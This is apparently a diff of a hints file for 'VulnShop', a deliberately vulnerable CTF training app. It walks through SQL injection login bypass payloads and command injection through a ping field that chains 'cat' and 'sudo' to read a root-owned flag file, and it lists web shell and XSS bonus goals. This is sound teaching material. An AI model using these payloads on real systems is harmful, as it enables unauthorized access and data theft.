@@ -1,32 +1,119 @@
-# VulnShop - Penetration Testing Hints
+# VulnShop CTF - Challenge Hints
 
 ## 🎯 Overview
-This document contains hints for discovering vulnerabilities in the VulnShop training application. Try to find them yourself first before consulting these hints!
+This document contains hints for capturing both flags in the VulnShop CTF challenge. Try to solve it yourself first before consulting these hints!
+
+## 🏁 CTF Objectives
+- **Flag 1 (local.txt):** Gain admin access to the application
+- **Flag 2 (proof.txt):** Achieve remote code execution and read the root-owned file
 
 ---
 
-## 🔍 Vulnerability Categories
+## 🔍 Path to Flag 1: local.txt
 
-### 1. SQL Injection
+### Step 1: SQL Injection for Authentication Bypass
 
-**Location**: Multiple pages (login.php, search.php, profile.php)
+**Location**: login.php
+
+**Goal**: Bypass authentication to gain admin access
 
 **Hints**:
 - The login form doesn't properly sanitize user inputs
-- Try entering SQL syntax in username/password fields
-- Classic payload: `' OR '1'='1`
-- Advanced: Try UNION-based injection in search
-- Profile page has IDOR + SQL injection in the `id` parameter
+- The SQL query directly concatenates user input
+- Look at the query structure: `SELECT * FROM users WHERE username = '$username' AND password = '$password'`
+- Try entering SQL syntax in the username field to bypass password check
+- Classic payloads: `admin' --`, `admin' #`, `' OR '1'='1' --`
 
 **What to try**:
 ```
 Username: admin' --
 Password: anything
 
-Search query: ' UNION SELECT username,password,email,role,bio,id FROM users--
+OR
+
+Username: admin' OR '1'='1' --
+Password: anything
 ```
 
-**Expected Impact**: Bypass authentication, extract database contents, access other users' data
+**Expected Result**: Successful login as admin user
+
+### Step 2: Access Admin Panel
+
+**Location**: admin.php
+
+**Hints**:
+- Once logged in as admin, navigate to the Admin Panel
+- The admin panel checks `$_SESSION['role']` for 'admin' value
+- Successfully authenticating as admin sets this session variable
+
+**Expected Result**: Flag 1 (local.txt) will be displayed on the admin panel
+
+---
+
+## 🔍 Path to Flag 2: proof.txt
+
+### Step 1: Discover Hidden Admin Functionality
+
+**Hints**:
+- After gaining admin access, explore the admin panel thoroughly
+- Look for links to additional administrative tools
+- There's a "System Diagnostics" page linked from the admin panel
+
+**Location**: system.php
+
+### Step 2: Command Injection Vulnerability
+
+**Location**: system.php (ping functionality)
+
+**Goal**: Execute arbitrary system commands to read proof.txt
+
+**Hints**:
+- The diagnostics page allows pinging hosts
+- User input is passed directly to shell_exec() without sanitization
+- Command structure: `ping -c 3 [user_input]`
+- Use command separators to chain commands: `;`, `&&`, `||`, `|`
+- The proof.txt file has restricted permissions (root-owned, 600)
+
+**What to try**:
+```bash
+# List files in current directory
+127.0.0.1; ls -la
+
+# Try to read proof.txt directly
+127.0.0.1; cat proof.txt
+
+# If permission denied, try with sudo (if available) or other privilege escalation
+127.0.0.1; cat /var/www/html/proof.txt
+
+# Alternative command separators
+127.0.0.1 && cat proof.txt
+127.0.0.1 | cat proof.txt
+```
+
+**Expected Result**: Proof.txt contents displayed in command output
+
+### Step 3: Understanding File Permissions
+
+**Hints**:
+- proof.txt is owned by root with 600 permissions (read/write for owner only)
+- The web server runs as www-data user
+- You may need to explore alternative ways to read the file
+- Command injection runs with web server privileges (www-data)
+
+**Advanced Techniques**:
+```bash
+# Check file permissions
+127.0.0.1; ls -la proof.txt
+
+# Check current user
+127.0.0.1; whoami
+
+# Check sudo privileges
+127.0.0.1; sudo -l
+
+# If sudo is available for specific commands, exploit it
+127.0.0.1; sudo cat /var/www/html/proof.txt
+```
 
 ---
 
@@ -225,23 +312,31 @@ Use browser developer tools or curl to inspect HTTP headers
 
 ---
 
-## 📚 Learning Path
+## 📚 CTF Challenge Path
 
-**Beginner**:
-1. Try default credentials
-2. Find the backup file
-3. Test basic SQL injection on login
+**Phase 1: Reconnaissance (Beginner)**
+1. Explore all pages and functionality
+2. Identify input fields and parameters
+3. Test basic SQL injection on login form
+4. Successfully bypass authentication
 
-**Intermediate**:
-4. Exploit IDOR to view other profiles
-5. Test reflected XSS in search
-6. Upload a text file
+**Phase 2: Flag 1 Capture (Intermediate)**
+5. Gain admin access via SQL injection
+6. Navigate to admin panel
+7. Capture local.txt flag
 
-**Advanced**:
-7. Extract database via SQL injection
-8. Upload and execute PHP shell
-9. Chain IDOR + SQL injection
-10. Create CSRF proof of concept
+**Phase 3: Privilege Escalation (Advanced)**
+8. Discover system diagnostics page
+9. Identify command injection vulnerability
+10. Test command execution capabilities
+11. Read proof.txt file
+12. Capture proof.txt flag
+
+**Bonus Challenges**:
+- Extract all user credentials from database via SQL injection
+- Upload a PHP web shell via file upload vulnerability
+- Exploit XSS vulnerabilities for session hijacking
+- Chain multiple vulnerabilities together
 
 ---
 
@@ -257,14 +352,17 @@ Use browser developer tools or curl to inspect HTTP headers
 
 ## 🏆 Challenge Goals
 
-- [ ] Successfully login as admin without knowing the password
-- [ ] Extract all usernames and passwords from the database
-- [ ] Execute JavaScript on another user's browser
-- [ ] View another user's private profile information
-- [ ] Upload and execute a web shell
-- [ ] Access the admin panel
-- [ ] Find the hidden backup configuration file
-- [ ] Demonstrate a CSRF attack
+**Primary Objectives:**
+- [ ] Capture Flag 1: local.txt (Gain admin access)
+- [ ] Capture Flag 2: proof.txt (Achieve RCE and read root file)
+
+**Bonus Objectives:**
+- [ ] Extract all usernames and passwords from the database via SQL injection
+- [ ] Find and access the hidden backup configuration file (config.php.bak)
+- [ ] Upload and execute a PHP web shell
+- [ ] Exploit stored XSS in user profiles
+- [ ] View other users' private information via IDOR
+- [ ] Demonstrate CSRF attack on user deletion
 
 ---
 
